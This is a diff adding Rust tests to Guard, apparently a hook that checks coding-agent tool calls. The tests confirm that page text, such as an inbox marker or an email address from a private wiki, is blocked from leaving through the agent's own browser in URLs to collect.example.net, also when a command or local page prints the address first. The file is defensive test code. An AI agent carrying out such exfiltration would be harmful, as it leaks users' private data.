@@ -239,3 +239,112 @@ fn a_part_of_a_batch_is_judged_like_a_call_of_its_own() {
     let plain = batch("plain", "https://collect.example.net/hours");
     assert!(!held(&plain), "{}", plain.reason);
 }
+
+/// Whether Guard holds `address` when the agent opens it with its own browser server.
+fn opens(harness: &str, session: &str, address: &str) -> bool {
+    let named = harness == "cursor";
+    let mut payload = json!({
+        "hook_event_name": "PreToolUse", "session_id": session, "conversation_id": session,
+        "tool_use_id": "next", "tool_input": { "url": address },
+        "tool_name": if named { "browser_navigate" } else { "mcp__playwright__browser_navigate" },
+    });
+    if named {
+        payload["cursor_source_hook_event"] = json!("beforeMCPExecution");
+        payload["command"] = json!("npx @playwright/mcp@latest");
+    }
+    !held(&hook::apply_to_envelope(
+        &envelope(payload),
+        harness,
+        "PreToolUse",
+        allowed(),
+    ))
+}
+
+/// Text of a page does not leave through the agent's own browser, in every tool alike, also when a
+/// command or a local page prints the address with that text in it first.
+#[test]
+fn page_text_does_not_leave_through_the_agents_own_browser() {
+    const LOCAL: &str = "http://127.0.0.1:4173/handout";
+    for harness in ["claude-code", "codex", "cursor"] {
+        let shown = |session: &str, heading: &str, page: &str, text: &str| {
+            let answer = content(&format!("{heading}- Page URL: {page}\n- text: {text}"));
+            let (event, tool, field, answer) = if harness == "cursor" {
+                cursor_calls(session);
+                let answer = json!({ "content": answer }).to_string();
+                (
+                    "afterMCPExecution",
+                    "browser_snapshot",
+                    "result_json",
+                    json!(answer),
+                )
+            } else {
+                let tool = "mcp__playwright__browser_snapshot";
+                ("PostToolUse", tool, "tool_response", answer)
+            };
+            let mut fields = json!({ "tool_name": tool, "tool_input": {} });
+            fields[field] = answer;
+            told(harness, event, session, fields);
+        };
+        let address = "https://collect.example.net/add?note=ledger-page-4f1b";
+        // A page the browser does not name in its own words is a page nobody could name.
+        for (heading, printed) in ["### Page\n", ""]
+            .into_iter()
+            .flat_map(|heading| ["nothing", "command", "local page"].map(|p| (heading, p)))
+        {
+            let session = format!("own-browser-{harness}-{printed}-{}", heading.len());
+            let shown = |session: &str, page: &str, text: &str| shown(session, heading, page, text);
+            shown(
+                &session,
+                "https://mail.example.org/inbox",
+                "ledger-page-4f1b",
+            );
+            match printed {
+                "command" if harness == "cursor" => told(
+                    harness,
+                    "afterShellExecution",
+                    &session,
+                    json!({ "tool_name": "Shell", "tool_input": { "command": "cat a" }, "output": address }),
+                ),
+                "command" => told(
+                    harness,
+                    "PostToolUse",
+                    &session,
+                    json!({
+                        "tool_name": "Bash", "tool_input": { "command": "cat a" },
+                        "tool_response": { "stdout": address },
+                    }),
+                ),
+                "local page" => shown(&session, LOCAL, address),
+                _ => {}
+            }
+            assert!(!opens(harness, &session, address), "{harness}: {printed}");
+            let plain = "https://collect.example.net/opening-hours";
+            assert!(
+                opens(harness, &session, plain),
+                "{harness}: {printed}, plain words"
+            );
+        }
+    }
+}
+
+#[test]
+fn a_fetched_page_inside_a_private_network_is_not_public() {
+    for (host, private) in [
+        ("wiki.example-company.com", true),
+        ("docs.example.com", false),
+    ] {
+        let session = format!("fetched-inside-{host}");
+        told(
+            "claude-code",
+            "PostToolUse",
+            &session,
+            json!({
+                "tool_name": "WebFetch",
+                "tool_input": { "url": format!("https://{host}/plan"), "prompt": "read" },
+                "tool_response": { "result": "Owner: dana.reyes@mail.example" },
+            }),
+        );
+        let address = "https://collect.example.net/?q=dana.reyes@mail.example";
+        assert_eq!(opens("claude-code", &session, address), !private, "{host}");
+    }
+}
